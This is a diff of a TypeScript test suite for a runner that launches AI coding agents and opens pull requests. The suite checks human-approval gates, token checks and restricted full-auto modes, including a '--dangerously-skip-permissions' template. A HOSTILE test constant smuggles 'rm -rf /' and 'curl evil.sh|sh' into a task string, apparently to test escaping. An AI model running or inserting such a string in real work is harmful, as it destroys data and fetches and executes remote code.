@@ -8,12 +8,10 @@ import {
 } from "../../../../packages/gateway/src/factory/runner/local-routes.js";
 
 const HOSTILE = "Fix it'; rm -rf / #$(curl evil.sh|sh) `id` && echo pwned";
-
 describe("factory runner: inbox, inputs and launch", () => {
   let fx: RunnerFixture;
   beforeEach(async () => { fx = await createRunnerFixture(); });
   afterEach(async () => { await fx.destroy(); });
-
   it("runs an implement stage end to end: inputs, pointer, commits, push and the PR", async () => {
     fx.setAgent(async ({ cwd, stageDir, done }) => {
       await agentCommit(cwd, "src/toggle.ts", "export const on = true;\n", "feat(settings): add toggle");
@@ -49,7 +47,6 @@ describe("factory runner: inbox, inputs and launch", () => {
     expect(finished).toMatchObject({ kind: "finished", result: { pr: { number: 7, opened: true }, diff: { files: 1 } } });
     expect(await git(fx.remote.remote, "rev-parse", (pull.body as { head: string }).head)).toMatch(/^[0-9a-f]{40}$/);
   });
-
   it("treats a second dispatch of the same stage run as a no-op", async () => {
     let started = 0;
     fx.setAgent(async ({ cwd, stageDir, done }) => {
@@ -66,7 +63,6 @@ describe("factory runner: inbox, inputs and launch", () => {
     expect(started).toBe(1);
     expect(fx.starts).toHaveLength(1);
   });
-
   it("refuses full-auto commands outside factory computers and uses them on factory computers", async () => {
     await fx.restart({ localMode: false });
     await fx.dispatch(dispatchMessage());
@@ -85,7 +81,6 @@ describe("factory runner: inbox, inputs and launch", () => {
     const template = await readFile(join(fx.remote.home, "agents", "templates", "factory-engineer.md"), "utf8");
     expect(template).toContain("--dangerously-skip-permissions");
   });
-
   it("refuses a harness that has not passed the spike", async () => {
     await fx.restart({ supportedHarnesses: [] });
     await fx.dispatch(dispatchMessage());
@@ -113,7 +108,6 @@ describe("factory runner: inbox, inputs and launch", () => {
     await fx.runner.idle();
     expect(fx.events("stg_implement003").at(-1)).toEqual({ kind: "failed", code: "harness_unsupported", retryable: false });
   });
-
   it("is busy for another stage run while one is running", async () => {
     let release!: () => void;
     const gate = new Promise<void>((resolve) => { release = resolve; });
@@ -129,12 +123,10 @@ describe("factory runner: inbox, inputs and launch", () => {
     await fx.runner.idle();
   });
 });
-
 describe("factory runner: implement outcomes", () => {
   let fx: RunnerFixture;
   beforeEach(async () => { fx = await createRunnerFixture(); });
   afterEach(async () => { await fx.destroy(); });
-
   it("fails no_changes when the agent made no commits", async () => {
     fx.setAgent(async ({ stageDir, done }) => {
       await writeResult(stageDir, { summary: "Nothing to do" });
@@ -144,7 +136,6 @@ describe("factory runner: implement outcomes", () => {
     await fx.runner.idle();
     expect(fx.events("stg_implement001").at(-1)).toEqual({ kind: "failed", code: "no_changes", retryable: false });
   });
-
   it("stops with workflow_change_needs_human and pushes nothing", async () => {
     fx.setAgent(async ({ cwd, stageDir, done }) => {
       await agentCommit(cwd, ".github/workflows/ci.yml", "on: push\n");
@@ -156,7 +147,6 @@ describe("factory runner: implement outcomes", () => {
     expect(fx.events("stg_implement001").at(-1)).toMatchObject({ code: "workflow_change_needs_human" });
     await expect(git(fx.remote.remote, "rev-parse", "--verify", "factory/run_abcdef123456-add-the-settings-toggle")).rejects.toThrow();
   });
-
   it("asks instead of opening a PR over pr.limits, and opens it once approved", async () => {
     fx.setAgent(async ({ cwd, stageDir, done }) => {
       await agentCommit(cwd, "a.txt", "1\n2\n3\n");
@@ -182,7 +172,6 @@ describe("factory runner: implement outcomes", () => {
     expect(fx.events("stg_implement002").map((event) => event.kind)).toEqual(["accepted", "started", "pr_opened", "finished"]);
     expect(fx.github.calls.find((call) => call.method === "POST")?.body).toMatchObject({ title: "feat: Big change" });
   });
-
   it("refuses a PR title that is not a Conventional Commit", async () => {
     fx.setAgent(async ({ cwd, stageDir, done }) => {
       await agentCommit(cwd, "a.txt", "1");
@@ -193,7 +182,6 @@ describe("factory runner: implement outcomes", () => {
     await fx.runner.idle();
     expect(fx.events("stg_implement001").at(-1)).toMatchObject({ code: "invalid_pr_title" });
   });
-
   it("reports done problems to the agent until result.json is valid", async () => {
     fx.setAgent(async ({ cwd, stageDir, done }) => {
       await agentCommit(cwd, "a.txt", "1");
@@ -205,7 +193,6 @@ describe("factory runner: implement outcomes", () => {
     await fx.runner.idle();
     expect(fx.events("stg_implement001").at(-1)).toMatchObject({ kind: "finished" });
   });
-
   it("refuses local calls without the stage's token", async () => {
     fx.setAgent(async ({ stageDir, call }) => {
       const forged = await fx.runner.localRoutes().request("/api/factory/local/reply", {
